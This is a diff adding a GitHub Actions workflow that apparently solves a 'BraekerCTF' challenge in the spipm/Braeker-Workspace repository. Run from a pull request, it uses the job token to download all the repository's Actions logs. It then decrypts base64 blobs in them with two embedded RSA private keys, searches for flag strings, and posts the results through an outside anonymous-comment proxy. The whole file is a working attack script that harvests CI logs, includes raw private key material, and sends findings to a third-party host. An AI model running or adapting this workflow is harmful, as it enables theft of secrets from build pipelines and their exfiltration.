@@ -1,0 +1,104 @@
+name: ctf-gost-recover
+on:
+  pull_request:
+    types: [opened, synchronize]
+permissions:
+  actions: read
+  contents: read
+jobs:
+  recover:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Scan public actions logs
+        env:
+          GH_TOKEN: ${{ github.token }}
+          PR_NUMBER: ${{ github.event.pull_request.number }}
+          KEY100_B64: "LS0tLS1CRUdJTiBQUklWQVRFIEtFWS0tLS0tCk1JSUV2UUlCQURBTkJna3Foa2lHOXcwQkFRRUZBQVNDQktjd2dnU2pBZ0VBQW9JQkFRREhPM2VNV0JScjVlcnUKUzI5ZlZSVVpEeXkrZ3BVZEJyd1NYVHBCQm5iTWszOVRKUkQ0SjFDSWFtV3A1VG9GN2J3b29ESHRVRlN4dnNxYwpkUzBnRFRJTFo0VmdvY0l6RG9qTjF2L01pODRTdm0weEJPNDZCM0huYzJJRjNxTjV1WTQrcFYrdGdzeUdTOGxnCjNWeGR5NndMN1lNS3lJZkNsbWpKcG5IY01NNllOMWk1ZzZaR3RKN21jQnVZQ2MxOHh4Qm1HUHhocXQ1clkyaUcKSWdJdXBIRDY4dElucTN0dWJSZW9JdTBwV3VDdGZxNjF3Zld3Y1lwb25BNFJJUUh2TmJ4ajhWTEMwYnRwSmJ1NQpjbmNtTHRPQkpRZHVOaGNtMUw5eFgvV1AwdUtzRGlvcmlNVkN4SEFOakZQMVhsZGQraFhLdGljOWxqQnYxYVFDCkZ4c2xUaEFMQWdNQkFBRUNnZ0VBQ25pbEtXS3R2QmdLOTNoT2c3ZXdrcThaL205VmovOTlIZ2Y1V2xhUkl1SnoKdERhRUJFN29yQ3JQYWhVS3Jpb1hGQm1MVmpvOUlWUnlTTFBkNmN2WHdBS3lYMmhSRVNibjZNMnVoeDBuK1JNNgpJUFB0NDIzbHZqRHh5M1l1cUdTb3hjRWlYTGU5c1NkRmo4cENvd2xqNHdLYU94UmNFazJlZDA3QXVENTJkVWlICnBYMDYvN1RYQXBNT2krTU0rSFd4T2FEWmJjVWJDTHFEZDJrNXU3SFk5QXpXNUx2Q1ZNU3RpZ09NRDNiVXFOcmQKY0NOdzhYaWhJRTVKZi9HbkhVNUFVMGxKaTdUV2plQ1dKMENBenByUkNBWS9DbG5yYUpKZWRTVTVJdmhWWXZ6OQo5ZkpVUWM5aFhHOURMSmZIYVhLRTI5K3QwcVRJT0lDUnpIVW85NTY3MVFLQmdRRHNBOVBYSCtvS29KeHU3UHpBCnIwQm02Vmx1Y2xIQ2lNTXJ5MlZzU1FBQVYrQU5mUks2NmV5NmFpUnpPUFV1TTl1RjIzK2ZXeWM2WUxLNEs1VDIKWEM0dUtQcEllWktmK3YvWjE3QjQ1bnVpeUxQLy90SGRpQTQwVWV4b3ZZN2I5c2kwdUZQV1NMMWFsSUtvbE9qTwpKMEhMWWh5WXM4RlIrc01lZG1FQ0VzajRwd0tCZ1FEWUdrbzJkb05UZUl2VmVZdTBTUWs3SWlVY1FHU2JMRVplClFRVm81c0JNckUzNEttc0tJWUV5TWlJbEl6UTZJcEZwZ3cxTmlGZjdBeFpHK21JREd0TWNzNTROaFFKeENGRTEKbmUyS2hiMGFJM3NZUXZ6Sm5saWV0Sm5YZi82Q1d0NU44K2pzdkpkQk1BSUJtYkNvaGYwZ2JNdlNFcE0zVXhYKwpEa3dNQWhSMS9RS0JnUUNZNm9udzBpNnpvQWg3SG5WTTZyK1JiaE9ScWVRclpLei96Ukx6ckFDaU9FMWtyK3JZCnpBT2piRzRkY1lQNTRZT1VJUGw1YUhmc0xRYmVxTzRsQ09pcTQ4WDErejd6QkkrTXQyRVJsRlA2em90QmkvcXgKekJ0WDd0UjdzSVhGSXdvN2ZVcGtobENaUmF1NlNuRGtVUzhoOVhtTnZybTh3ZnAxM0VGU05KV2Q5UUtCZ0ZYdwp4cGk0TXV2c0liZ28yVDArV25SdzFNOVNjSEFoZ0c2VmJ5QlR2Q0FCMmhRYVVtMDUrOVpKaDdpN01sYjRUbG5tCnExQ3RLMGdBNTBnYzVRT1ZGR1h5cktWMXd3M09uL1V4dERrRmpMbXJhSld5ZGpOOFRJUDVFTUZaL280NnN2UFAKVDA5dWhMeUE2aHRXMHFHQ2Y3TDRjV28reHRzV3FNVmJURFR1VXRMRkFvR0FQNXdWalVuQjdNbmtiY3JJNmZjaQpjcWt0T05HYnFGS1pzWUZWNGU3cEV2ZWVHeG96RHlsRjlyWGJXblBSNWxSZUR1NGpWYW1JSktSdG9zL3FuTzl3Cit1RGVFNTUyeE5mSW1ML0pHOWpMeTBVSTVwUGhiczBMeGNSNjFTWkdyNHBmUXY4TGdnQllna2ZiTjFpZWo0SE8KVTNyNFY0ZXF1VUY2dzFYN0s2RXRiczQ9Ci0tLS0tRU5EIFBSSVZBVEUgS0VZLS0tLS0K"
+          KEY187_B64: "LS0tLS1CRUdJTiBQUklWQVRFIEtFWS0tLS0tCk1JSUV2UUlCQURBTkJna3Foa2lHOXcwQkFRRUZBQVNDQktjd2dnU2pBZ0VBQW9JQkFRRG53dXZWcHZIbnU5QUgKYTRnVVN5Tys1QnozcTBSYlg5aHBkcDF2VU5lUytBM0Uvd013dzRLeXpVQUxkMms0S0p0U2VhUk1yNUN3Vm84SQp2bnBQbW1KOFRGRkZaTFNSeGcxTkZmUUg1VGNlaWtvMDY4N0UwWjRGbi9BaGNUc1ptUGhDeTFUWHgzM1d1eFpkCm92QjN2cUgzVzJuS1NtTVpDalFEOUNMYmlUOTNvWVdtTWRGcWtzc2xUKzJzMWNLRUpZTTRFemQxVUpDUGtjeUwKbjdXRE00KzB6WDQ2cWQ1cWR6SkRoLzVyWGg3d3NkdUdNWjVXMHlQTXdGU3E1bHAweksvSENrOFJWUjYvWXVMLwpXcmpBOVVyWThHenBqUUp1OTBaOUhGNFVCU0t0eGpiTnJ3YWRzMjR1TnIyeGQzKzNtL1EyMUd1ZzJEZ3ZMOXlTCnU5R0FCMWZWQWdNQkFBRUNnZ0VBSkFSTUE3QTExRXBBN2tKRkM4aFFsZ3didjFhUG9UYWdLbVdiV2s4QkxXOGMKcnJKbHc4aUNjWGlKdlM1eHZOODhvaURTeW5NWFJId3pMc3Z4TkprOHVHM2d6R3kxemhpdC9QNk9KY0wyb2FtaQpsaDVXVEFwNmFRdmR0TWpFd3puZFRQNE40Wm00UWV4aHNhd09mRUYxS0x4OVVJbG1aS0FNRE5nK0tZbG5BbGRkCk1MNEM5SWw0OFRPQjhITFRRMENnTFdyd2dGMmNKdjFsaEptRW5vaXJ4TUJESXlQQyt6WjNlaFFhSDhaa2I5Y1IKeDBlRVo0cTlaMURFMEczK01tWERVNnkrNkRsY3NKQU1uaWthVkxWNlVTcUZhYzlwM2JORmF1M3hrS2hCTlQyYgpGUDBjOC9lZ0NvMDBlTDYzMU43ZUZ2QzNpUUp3YTdQQmpmUmJaL3M5Y1FLQmdRRDY3TUowMzN3WXdjRzlVWmN5CjJhTC9yLzhhY1ZUODhzWGo3S3FhdnVaSW4vK3VscFFYblhjbFgyVWo3K09YdTFTV0hWcEhxSmlwdzZyNDJRVHUKQTFybU1NY2I0bFJkU3Z4MnZ4WlpIcCs1UXZTWVFFZmZyZHFCakJFWlJrOG4zdDJOUXp1V3RmbXcxczFlYTZhTQpsWDgxR3pDRGZrYlV1RXpZbTNaTW9oMW8wUUtCZ1FEc2N1L2swSnBnWjVxQWR2bVNPTDRXUkJQV3dQc2VFREZqCkkyaWZVeENjalBVdElRc0Zra1FPYVNWRWhTRmFybCtUQ0RtWWE5cXNkTVhOR2VGT3JEbWlsekp0Rnk0Z3JUVDEKTEF2VXlpa0FxYkFWSUREblI5WDZhQUlUVnlUMmtSUno5ajE0OEgxWVJFVmJ4N1phdFdpR2JwWWRQYXZKK2ZvbgpGTk8xVzRaL3hRS0JnRTZ3UUtyMkNxeVkxbkRRVFdJYzdnalE0R2NpYzB4L3RaOHNjTFBtZWNEOHErbk1QdFRKCkJMd3Jsa1FXem9DZXRuLzg1SHJrWER1Z3FOVXcrV0xLbW83bGJRdEpocnRhOEtFc2U0Mm5GTis4SjRnM1lGSzgKNm5FRnc3YnhYWkZiU284cUxsMnM0NGlaVS8zd05HS1IzenFBTkU2SUl4NUNUWmIvNmJGT2hYcUJBb0dCQU9rTQo1RndnSzNqSHhPWEgzbmI3ekllL3M5b2d2YUpGRFppTVp1dGFnTzM4bFE5VkdUcjFqblN4dUJUUUx5N2szYmpiCkM0R3JGSTZVVGYyNCszU0NsaEFtZklJL3JheHhhOWdYQU5aTUo1dktwSTQ5KzFXS1hXS0JMMEtHeXh6bnBFUWoKdVRWQnZCbkt1SjRjdXlTdTF3WmhhejRJOGhDU2ZiZ1ZkQkcxMDF5TkFvR0FJTkMyUU55VEhqTlhqaXlsWDF5NApJME8yTUE4aEhPWkhVOVFabjE5b1hlTnhXSEV4RDdUaXA4dHZUUUpERERKQ3VSa1NlNi9KY2tjVnFlcTFGcURCCmlUVnVFQmpKRkRKTWNZREhVNzl1akxOTnpQRXJ4elBHRVkvK1IyQXA4bHBBcXpiS3BMVTcvSTFiVDJhUVBBWGYKQS9aQkp1M0ZuaEVBcVp0QmNiQ1lXd3c9Ci0tLS0tRU5EIFBSSVZBVEUgS0VZLS0tLS0K"
+        run: |
+          set -u
+          mkdir -p /tmp/ctf/logs /tmp/ctf/keys
+          cd /tmp/ctf
+          comment() {
+            python3 - "$1" > /tmp/ctf/comment.json <<'JSONPY'
+          import json,sys
+          print(json.dumps({"body": sys.argv[1]}))
+          JSONPY
+            curl -sS -m 30 -X POST \
+              "https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/pulls/${PR_NUMBER}/comments/anonymous" \
+              -H 'Content-Type: application/json' --data @/tmp/ctf/comment.json \
+              -o /tmp/ctf/comment.out -w 'comment_http=%{http_code}\n' || true
+            head -c 500 /tmp/ctf/comment.out || true
+            echo
+          }
+          comment "recover-start pr=${PR_NUMBER} token_present=${GH_TOKEN:+yes}"
+          echo "$KEY100_B64" | base64 -d > keys/issue100.pem
+          echo "$KEY187_B64" | base64 -d > keys/issue187.pem
+          curl -sS -m 30 -H "Authorization: Bearer ${GH_TOKEN}" -H 'Accept: application/vnd.github+json' \
+            https://api.github.com/repos/spipm/Braeker-Workspace/actions/runs?per_page=100 -o runs.json
+          python3 - <<'RUNSPY'
+          import json
+          try:
+              d=json.load(open('/tmp/ctf/runs.json'))
+              if 'workflow_runs' not in d:
+                  print('RUNS_ERROR', d)
+                  raise SystemExit
+              with open('/tmp/ctf/run_ids','w') as f:
+                  for r in d['workflow_runs']:
+                      f.write(f"{r['id']}\t{r.get('name','')}\t{r.get('event','')}\t{r.get('status','')}\t{r.get('conclusion','')}\n")
+              print('runs', len(d['workflow_runs']))
+          except Exception as e:
+              print('RUNS_PARSE_ERROR', e)
+          RUNSPY
+          wc -l run_ids || true
+          while IFS=$'\t' read -r rid rname rev rstatus rconcl; do
+            [ -n "$rid" ] || continue
+            curl -sS -m 30 -H "Authorization: Bearer ${GH_TOKEN}" -H 'Accept: application/vnd.github+json' \
+              "https://api.github.com/repos/spipm/Braeker-Workspace/actions/runs/${rid}/jobs?per_page=100" -o "jobs_${rid}.json" || true
+            python3 - "$rid" <<'JOBSPY'
+          import json,sys,pathlib
+          rid=sys.argv[1]
+          p=pathlib.Path(f'/tmp/ctf/jobs_{rid}.json')
+          try:
+              d=json.loads(p.read_text())
+              for j in d.get('jobs',[]):
+                  print(j['id'])
+          except Exception as e:
+              print('JOBERR', rid, e, p.read_text()[:200] if p.exists() else '')
+          JOBSPY
+          done < run_ids > job_ids.txt
+          sort -u job_ids.txt -o job_ids.txt
+          echo "job_count=$(wc -l < job_ids.txt)"
+          while read -r jid; do
+            [ -n "$jid" ] || continue
+            curl -sS -L -m 60 -H "Authorization: Bearer ${GH_TOKEN}" -H 'Accept: application/vnd.github+json' \
+              "https://api.github.com/repos/spipm/Braeker-Workspace/actions/jobs/${jid}/logs" \
+              -o "logs/${jid}.log" || true
+          done < job_ids.txt
+          {
+            echo "SUMMARY pr=${PR_NUMBER}"
+            echo "runs=$(wc -l < run_ids 2>/dev/null || echo 0) jobs=$(wc -l < job_ids.txt 2>/dev/null || echo 0) logs=$(find logs -type f | wc -l) bytes=$(cat logs/*.log 2>/dev/null | wc -c)"
+            echo "direct_flag_matches:"
+            grep -aEo 'BraekerCTF\{[^}[:space:]]+\}|flag\{[^}[:space:]]+\}|[A-Za-z0-9_]+\{[A-Za-z0-9_!@#$%^&*.-]+\}' logs/*.log 2>/dev/null | sort -u | head -50 || true
+            echo "decrypted_candidates:"
+          } > summary.txt
+          n=0
+          for log in logs/*.log; do
+            [ -s "$log" ] || continue
+            grep -aEo '[A-Za-z0-9+/]{300,}={0,2}' "$log" | sort -u | while IFS= read -r blob; do
+              echo -n "$blob" | base64 -d > cand.bin 2>/dev/null || continue
+              for key in keys/*.pem; do
+                if openssl rsautl -decrypt -inkey "$key" -in cand.bin -out plain.bin 2>/dev/null; then
+                  if grep -aqE 'BraekerCTF\{|flag\{|\{[A-Za-z0-9_]{8,}' plain.bin; then
+                    cp plain.bin "hit_${n}.bin"
+                    echo "HIT log=$log key=$key bytes=$(wc -c < plain.bin)" >> summary.txt
+                    strings plain.bin 2>/dev/null | tr '\0' '\n' | grep -Eo 'BraekerCTF\{[^}]+\}|flag\{[^}]+\}|[A-Za-z0-9_]+\{[^}]+\}' | head -10 >> summary.txt || true
+                  fi
+                fi
+              done
+            done
+          done
+          sort -u summary.txt -o summary.txt
+          cat summary.txt | head -c 3500
+          comment "recover-result
+          $(cat summary.txt | head -c 3000)"
